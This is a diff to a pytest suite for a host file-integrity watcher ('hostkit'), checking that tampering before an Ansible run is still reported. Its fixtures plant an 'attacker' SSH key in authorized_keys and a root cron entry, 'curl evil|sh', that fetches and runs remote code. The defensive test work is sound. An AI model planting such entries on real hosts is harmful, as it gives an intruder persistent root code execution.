@@ -9,6 +9,7 @@ import gzip
 import importlib.util
 import json
 import os
+import shutil
 import types
 
 HERE = os.path.dirname(__file__)
@@ -221,63 +222,112 @@ def test_certificates_expiring_within_the_warning_window_are_findings(tmp_path):
     assert sec.cert_findings(str(tmp_path / "absent"), now, 21) == {}
 
 
-# -- hostkit's own runs and the watch (R38) -------------------------------------
+# -- hostkit's own runs and the watch (R38, R40) --------------------------------
+# Cases A-D and the control are the release review's reproductions.
 
 def run_conf(tmp_path):
-    watched = tmp_path / "etc"
-    (watched / "units").mkdir(parents=True)
-    (watched / "ssh").mkdir()
-    return {"STATE_DIR": str(tmp_path / "state"), "REPORT_DIR": str(tmp_path / "reports"),
-            "WATCH_FILES": f"{watched / 'units'} {watched / 'ssh'}", "RUN_MARK": str(tmp_path / "run-start"),
-            "RUN_MARK_HOURS": "3"}, watched
+    etc = tmp_path / "etc"
+    (etc / "cron.d").mkdir(parents=True)
+    (etc / "ssh.d").mkdir()
+    ak = etc / "authorized_keys"
+    ak.write_text("ssh-ed25519 AAAA admin1\n")
+    (etc / "ssh.d" / "hardening.conf").write_text("PasswordAuthentication no\n")
+    conf = {**sec.DEFAULTS, "STATE_DIR": str(tmp_path / "state"), "REPORT_DIR": str(tmp_path / "rep"),
+            "WATCH_FILES": f"{ak} {etc / 'cron.d'} {etc / 'ssh.d'}", "RUN_MARK": str(tmp_path / "run-start")}
+    st = sec.State(conf, "watch")
+    st.data["learned"]["files"] = sec.file_digests(conf["WATCH_FILES"].split())
+    st.save()
+    return conf, etc, ak
 
 
-def test_a_run_learns_what_it_wrote_and_leaves_other_changes_to_the_watch(tmp_path):
-    import time
-    conf, w = run_conf(tmp_path)
-    for p, text in ((w / "units" / "old.timer", "old"), (w / "units" / "kept.timer", "k"),
-                    (w / "ssh" / "hardening.conf", "v1"), (w / "ssh" / "planted.conf", "p1")):
-        p.write_text(text)
-    before = sec.file_digests(conf["WATCH_FILES"].split())
-    (w / "ssh" / "planted.conf").write_text("changed by someone else, before the run")
-    time.sleep(1.1)
-    start = time.time()
-    time.sleep(1.1)
-    (w / "units" / "old.timer").unlink()                          # the rename removes a unit
-    (w / "units" / "new.timer").write_text("new")                 # and the host run writes another
-    (w / "ssh" / "hardening.conf").write_text("v2")
-    after = sec.file_digests(conf["WATCH_FILES"].split())
-    base, accepted = sec.accept_run_changes(before, after, start)
-    assert accepted == sorted([str(w / "units" / "old.timer"), str(w / "units" / "new.timer"),
-                               str(w / "ssh" / "hardening.conf")])
-    # The next watch: only the change made before the run is reported.
-    assert sec.changes(base, after) == [f"changed {w / 'ssh' / 'planted.conf'}"]
+def atomic_write(path, text):        # how Ansible's lineinfile, template and copy write
+    tmp = path.parent / (".ansible_tmp" + path.name)
+    tmp.write_text(text)
+    os.replace(tmp, path)
 
 
-def test_the_watch_waits_for_a_run_in_progress_and_ignores_a_stale_mark(tmp_path):
-    import time
-    conf, w = run_conf(tmp_path)
-    (w / "units" / "a.timer").write_text("a")
-    state = sec.State(conf, "watch")
-    state.data["learned"]["files"] = {}
-    report = sec.Report(conf, "watch", True)
-    digests = sec.file_digests(conf["WATCH_FILES"].split())
-    open(conf["RUN_MARK"], "w").write(f"{int(time.time())}\n")
-    assert sec.watched_file_events(conf, state, report, digests, False) == []
-    assert state.data["learned"]["files"] == {}                    # baseline kept for after the run
-    open(conf["RUN_MARK"], "w").write(f"{int(time.time()) - 4 * 3600}\n")
-    assert sec.watched_file_events(conf, state, report, digests, False) == [f"host: new file {w / 'units' / 'a.timer'}"]
+def next_watch(conf):
+    st = sec.State(conf, "watch")
+    return sec.watched_file_events(conf, st, sec.Report(conf, "watch", True),
+                                   sec.file_digests(conf["WATCH_FILES"].split()), False)
 
 
-def test_run_end_learns_and_clears_the_mark(tmp_path):
-    import time
-    conf, w = run_conf(tmp_path)
-    state = sec.State(conf, "watch")
-    state.data["learned"]["files"] = sec.file_digests(conf["WATCH_FILES"].split())
-    state.save()
-    open(conf["RUN_MARK"], "w").write(f"{int(time.time()) - 1}\n")
-    (w / "units" / "hostkit-backup.timer").write_text("unit")
+def test_a_change_made_before_the_run_is_reported_even_when_the_run_rewrites_that_file(tmp_path, capsys):
+    conf, etc, ak = run_conf(tmp_path)                                         # case A
+    ak.write_text(ak.read_text() + "ssh-ed25519 BBBB attacker\n")
+    sec.cmd_run_start(conf, False)
+    atomic_write(ak, ak.read_text() + "ssh-ed25519 CCCC admin2\n")              # the ssh role adds a key
     sec.cmd_run_end(conf, False)
+    assert next_watch(conf) == [f"host: changed {ak}"]
+
+
+def test_a_file_planted_before_the_run_is_reported_and_one_written_during_it_is_listed(tmp_path, capsys):
+    conf, etc, ak = run_conf(tmp_path)                                         # case B
+    (etc / "cron.d" / "x").write_text("* * * * * root curl evil|sh\n")
+    sec.cmd_run_start(conf, False)
+    (etc / "cron.d" / "x").write_text("* * * * * root curl evil|sh\n")         # rewritten during the run
+    (etc / "cron.d" / "y").write_text("written by someone else during the run\n")
+    sec.cmd_run_end(conf, False)
+    out = capsys.readouterr().out
+    assert next_watch(conf) == [f"host: new file {etc / 'cron.d' / 'x'}"]
+    assert "1 watched file(s) changed during the run" in out and str(etc / "cron.d" / "y") in out
+
+
+def test_a_removal_before_the_run_is_reported_whatever_the_run_writes_nearby(tmp_path):
+    conf, etc, ak = run_conf(tmp_path)                                         # case C
+    hardening = etc / "ssh.d" / "hardening.conf"
+    hardening.unlink()
+    sec.cmd_run_start(conf, False)
+    atomic_write(etc / "ssh.d" / "other.conf", "X\n")
+    sec.cmd_run_end(conf, False)
+    assert next_watch(conf) == [f"host: removed {hardening}"]
+
+
+def test_a_folder_removed_before_the_run_is_reported(tmp_path):
+    conf, etc, ak = run_conf(tmp_path)                                         # case D
+    shutil.rmtree(etc / "ssh.d")
+    sec.cmd_run_start(conf, False)
+    sec.cmd_run_end(conf, False)                                               # a deploy that never touches it
+    assert next_watch(conf) == [f"host: removed {etc / 'ssh.d' / 'hardening.conf'}"]
+
+
+def test_a_change_before_a_run_that_leaves_it_alone_is_reported(tmp_path):
+    conf, etc, ak = run_conf(tmp_path)                                         # the control
+    ak.write_text(ak.read_text() + "ssh-ed25519 BBBB attacker\n")
+    sec.cmd_run_start(conf, False)
+    sec.cmd_run_end(conf, False)
+    assert next_watch(conf) == [f"host: changed {ak}"]
+
+
+def test_the_runs_own_writes_and_removals_are_learnt(tmp_path, capsys):
+    conf, etc, ak = run_conf(tmp_path)
+    sec.cmd_run_start(conf, False)
+    atomic_write(ak, ak.read_text() + "ssh-ed25519 CCCC admin2\n")
+    (etc / "ssh.d" / "hardening.conf").unlink()
+    (etc / "cron.d" / "hostkit-backup").write_text("unit\n")
+    sec.cmd_run_end(conf, False)
+    assert next_watch(conf) == []
     assert not os.path.exists(conf["RUN_MARK"])
-    learnt = sec.State(conf, "watch").data["learned"]["files"]
-    assert str(w / "units" / "hostkit-backup.timer") in learnt
+    assert "3 watched file(s) changed during the run" in capsys.readouterr().out
+
+
+def test_the_watch_waits_for_a_run_in_progress_but_not_for_a_stale_or_old_style_mark(tmp_path):
+    import json, time
+    conf, etc, ak = run_conf(tmp_path)
+    ak.write_text("changed\n")
+    sec.cmd_run_start(conf, False)
+    assert next_watch(conf) == []                                              # left for after the run
+    mark = json.load(open(conf["RUN_MARK"]))
+    mark["start"] -= int(conf["RUN_MARK_HOURS"]) * 3600 + 1                     # a run that stopped early
+    json.dump(mark, open(conf["RUN_MARK"], "w"))
+    assert next_watch(conf) == [f"host: changed {ak}"]
+    open(conf["RUN_MARK"], "w").write(f"{int(time.time())}\n")                 # 0.3.1 candidate's mark
+    assert sec.run_mark(conf) is None
+
+
+def test_run_end_without_a_mark_learns_nothing(tmp_path, capsys):
+    conf, etc, ak = run_conf(tmp_path)
+    ak.write_text("changed\n")
+    sec.cmd_run_end(conf, False)
+    assert "no run in progress" in capsys.readouterr().out
+    assert next_watch(conf) == [f"host: changed {ak}"]
